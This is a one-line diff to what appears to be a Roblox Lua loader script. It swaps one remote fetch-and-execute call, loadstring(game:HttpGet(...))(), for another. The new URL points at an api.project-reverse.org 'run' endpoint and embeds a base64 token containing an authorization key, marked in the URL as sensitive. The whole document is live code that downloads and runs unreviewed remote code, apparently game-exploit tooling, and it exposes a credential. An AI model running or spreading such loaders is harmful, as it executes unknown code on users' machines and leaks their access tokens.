@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://cdn.sourceb.in/bins/kzpZGbmVoC/0"))()
+loadstring(game:HttpGet("https://api.project-reverse.org/run/DONT_SHARE_THIS_SCRIPT_THIS_CONTAINS_YOUR_SENSETIVE_INFO/eyJpZCI6IjVmZWM0MTlmLWNkZGQtNGMwMS04Zjg3LTQyMWJlOTlkMTQ1MCIsImF1dGhvcml6YXRpb25LZXkiOiIkMmIkMTAkTDF0cC81RjlTR1ZDZE5MM2EzUVZMZVM0R2ZxZ2U0LjVCa1FiaHhaVm9zTndZSHB5NjBPdTIiLCJraW5kIjoiam9pbmVyIn0"))()
